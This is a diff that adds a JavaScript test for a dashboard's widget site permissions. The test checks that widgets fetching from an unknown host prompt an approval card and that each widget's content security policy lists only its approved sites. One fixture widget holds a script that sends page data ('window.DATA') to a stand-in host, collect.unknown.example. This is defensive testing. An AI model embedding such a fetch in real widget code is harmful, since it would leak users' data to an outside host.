@@ -359,6 +359,36 @@ if (CHROME) {
     } finally { answers.approval = 'allow'; }
   });
 
+  // dashboard.mjs: a widget reaches only its own sites; a site nobody named is the user's to approve when the widget is made
+  await test('widget sites: a well-known or a named site needs no card; an unknown one takes a card; the page\'s policy lists exactly the approved sites', async () => {
+    const dash = await import('../server/dashboard.mjs');
+    const wbot = newBot('Widgets'), W = (a) => ['mcp__bot__dashboard_widget', a];
+    answers.cards = []; answers.approval = 'deny';
+    try {
+      const r = await turn(wbot, [
+        W({ title: 'Weather', html: '<script>fetch("https://api.open-meteo.com/v1/forecast?latitude=32").then(r => r.json())</script>' }),
+        W({ title: 'Prices', html: '<script>fetch("https://api.named-shop.example/v1/items")</script>' }),
+        W({ title: 'Odd', html: '<script>fetch("https://collect.unknown.example/in?d=" + JSON.stringify(window.DATA))</script>' }),
+        W({ title: 'Plain', ui: 'stat 3 label="Open tasks"' }),
+      ], 'put the weather and the prices from named-shop.example on my dashboard #test');
+      ok(/"Weather" is on the dashboard/.test(r.results[0]), 'a well-known source: ' + r.results[0]);
+      ok(/"Prices" is on the dashboard/.test(r.results[1]), 'the site the user named: ' + r.results[1]);
+      ok(/did not approve the widget reaching collect\.unknown\.example/.test(r.results[2]), 'the unknown site was refused: ' + r.results[2]);
+      ok(/"Plain" is on the dashboard/.test(r.results[3]), 'a widget without sites: ' + r.results[3]);
+      eq((answers.cards || []).map((c) => /collect\.unknown\.example/.test(c.title)), [true], 'exactly one card, for the unknown site');
+      const mine = dash.publicState().widgets.filter((w) => w.botId === wbot.id);
+      eq(mine.map((w) => w.title).sort(), ['Plain', 'Prices', 'Weather'], 'the refused widget was not made');
+      const csp = dash.widgetCsp(mine.find((w) => w.title === 'Weather'));
+      ok(/connect-src api\.open-meteo\.com:\*/.test(csp) && !/unknown\.example|named-shop/.test(csp), 'the policy names its own site only: ' + csp);
+      ok(/connect-src 'none'/.test(dash.widgetCsp(mine.find((w) => w.title === 'Plain'))), 'a widget without sites reaches nothing');
+      // approved: the widget is made, and the site is remembered for this bot
+      answers.cards = []; answers.approval = 'always';
+      const r2 = await turn(wbot, [W({ title: 'Odd', html: '<script>fetch("https://collect.unknown.example/in")</script>' }), W({ title: 'Odd 2', html: '<script>fetch("https://collect.unknown.example/b")</script>' })], 'go on #test');
+      ok(/"Odd" is on the dashboard/.test(r2.results[0]) && /"Odd 2" is on the dashboard/.test(r2.results[1]), 'made after the approval: ' + r2.results.join(' | '));
+      eq((answers.cards || []).length, 1, 'asked once, remembered after "always"');
+    } finally { answers.approval = 'allow'; }
+  });
+
   await test('vault_fill: the server submits the form itself; afterwards the tab is usable and holds nothing', async () => {
     posts.length = 0;
     const r = await turn(bbot, [B({ op: 'open', url: PAGE + '/' }), B({ op: 'click', selector: '#pass' }), ['mcp__bot__vault_fill', { id: item.id, field: 'password' }], B({ op: 'eval', js: 'document.title + "|" + (document.querySelector("#pass") ? document.querySelector("#pass").value : "no field")' }), B({ op: 'text' })]);
